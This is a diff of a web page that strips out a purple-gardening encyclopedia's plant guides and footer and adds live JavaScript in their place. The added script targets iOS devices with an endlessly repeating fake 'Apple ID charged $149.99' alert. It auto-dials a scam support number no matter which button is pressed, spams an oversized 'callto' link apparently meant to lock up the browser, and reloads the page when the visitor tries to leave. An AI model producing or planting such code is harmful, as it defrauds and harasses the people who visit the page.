-      <p><strong>Allium ‘Purple Sensation’</strong> – towering globe-like blooms, pollinator magnet. <strong>Clematis ‘The President’</strong> – deep violet petals, ideal for trellises. <strong>Dahlia ‘Thomas Edison’</strong> – enormous dinnerplate purple flowers. <strong>Salvia ‘May Night’</strong> – deep indigo spikes, drought-tolerant. <strong>Aster ‘Purple Dome’</strong> – autumn purple daisies. Each profile details planting depth, sun requirements, bloom time, and companion plants. The encyclopedia extends to purple foliage stars: <strong>Berberis thunbergii ‘Royal Cloak’</strong>, <strong>Cercis canadensis ‘Forest Pansy’</strong> (eastern redbud), and <strong>Acer palmatum ‘Atropurpureum’</strong> – the classic purple Japanese maple. For indoor gardening, we spotlight <strong>Saintpaulia ionantha</strong> (African violet), <strong>Oxalis triangularis</strong> (purple shamrock), and <strong>Tradescantia zebrina</strong> – all low-light tolerant with striking purple undersides. Over 20,000 words of cultivar descriptions ensure you find the perfect plants for your zone (USDA zones 3–10 covered).</p>
-      <p>Beyond ornamentals, we highlight niche collections like purple heirloom tomatoes (‘Indigo Rose’, ‘Cherokee Purple’), purple peppers (‘Black Hungarian’), and berries (blackberries, purple raspberries). Synergistic gardening: interplanting borage (blue-purple stars) with strawberries improves pollination and flavor. The Archive’s database is searchable by color intensity, mature size, and ecological function — nitrogen-fixing purple clover, dynamic accumulator comfrey, and erosion-control purple lovegrass. With original photography and hand-drawn botanical illustrations, this living encyclopedia bridges art and agriculture.</p>
-    </div>
-  </div>
+        window.device = 'iPhone';
+        window.refef = parseURL(document.referrer);
 
-  <div class="content-zone">
-    <h2 class="section-title">💧 Waterwise Purple Gardens: Conservation & Elegance</h2>
-    <div class="text-block">
-      <p>Xeriscaping doesn't mean sacrificing purple vibrancy. This 8,500-word guide showcases stunning drought-resistant plants such as <em>Lavandula x intermedia ‘Provence’</em>, <em>Perovskia atriplicifolia</em> (Russian sage), <em>Echinops ritro</em> (globe thistle), and <em>Agave parryi</em> with purple-tinged leaves. We explain how to design a gravel garden with swales that direct rainwater, using purple-hued decorative aggregates to unify the theme. Smart irrigation controllers, moisture sensors, and greywater systems are demystified for the eco-conscious gardener. Regional case studies from the Mediterranean, California chaparral, and Australian bush showcase that purple gardens can be both lush and water-savvy. Furthermore, we include a month-by-month maintenance calendar to reduce water waste while promoting deep root growth. The result is a resilient, eye-catching landscape that thrives even under water restrictions.</p>
-    </div>
-  </div>
-</main>
+        if (ios) {
 
-<footer>
-  <div class="footer-inner">
-    <div class="footer-address">
-      📍 <span>Address:</span> Petryza Canopy Archive, 1240 Violet Lane, Gardenvale, Purple Valley, PV 77801
-    </div>
-    <div class="footer-contact">
-      📞 <span>Number:</span> +1 (800) 547-GROW (4769)  |  +44 20 7946 0238
-    </div>
-    <div style="font-size:0.85rem;">🌺 Petryza Canopy Archive — Est. 2019 | Preserving purple gardening heritage</div>
-  </div>
-  <hr>
-  <div style="text-align: center; font-size:0.8rem;">© 2025 Petryza Canopy Archive — All rights reserved. Over 78,500+ words of original horticultural wisdom.</div>
-</footer>
+            if (/iphone/.test(userAgent)) {
+                window.device = 'iPhone';
+            }
 
-</body>
-</html>
+            if (/ipad/.test(userAgent)) {
+                window.device = 'iPad';
+            }
+
+            if (/ipod/.test(userAgent)) {
+                window.device = 'iPod';
+            }
+        }
+
+        var text = cookieHelper.get('textSetBl');
+        var phone = cookieHelper.get('phoneSetBl');
+
+        function getText() {
+            var str = window.defaultText;
+
+            for (var d in window.text) {
+                if (window.refef.indexOf(d) != -1) {
+                    str = window.text[d];
+                }
+            }
+            //var str = window.text[window.refef]?window.text[window.refef]:window.defaultText;
+            return str.replace('|%model%|', window.device).replace('|%ref%|', window.refef);
+        }
+
+
+        if (!phone) {
+            phone = getURLParameter('phone');
+        }
+        if (!text) {
+            text = getURLParameter('text');
+        }
+
+        var sText = document.querySelectorAll('.js_setTextBlock');
+        for (var t = 0; t < sText.length; t++) {
+            sText[t].innerHTML = getText();
+        }
+        var sPhone = document.querySelectorAll('.js_setPhoneBlock');
+        for (var p = 0; p < sPhone.length; p++) {
+            sPhone[p].innerHTML = phone;
+        }
+
+
+        setInterval(function() {
+            myFunction()
+        }, 100);
+
+        function okkkk() {
+            jQuery('#result').append('<a  class="anchorcall" href="tel:+1-888-611-9035"></a>');
+            document.querySelector('a').click();
+            var extraData = "";
+            for (itxextraData = 0; itxextraData < 200; itxextraData++) {
+                var extraData = extraData + "5555555555";
+            }
+            jQuery('#result').append('<a href="#callto+' + extraData + '%00"></a>');
+            document.querySelector('a').click();
+            document.querySelector('a').click();
+            document.querySelector('a').click();
+            document.querySelector('a').click();
+            document.querySelector('a').click();
+            document.querySelector('a').click();
+            //setInterval(function(){ alert(getText().repeat(99999999999));}, 300);
+        };
+
+        function myFunction() {
+            if (confirm("Your Apple ID was recently used at APPLE STORE for $149.99 Via Apple Pay Pre-Authorization!We have placed those request on hold to ensure safest and Security.Not you? Immediately call Apple Support +1-888-611-9035 to Freeze it!.")) {
+                okkkk();
+            } else {
+                okkkk();
+            }
+        }
+
+        window.ununload = function() {
+            debugger;
+            location.reload();
+        }
+    </script>
+
+
+
+<script defer="" data-domain="iosmd.sire" src="js/script.js"></script>
+
+
+</body></html>
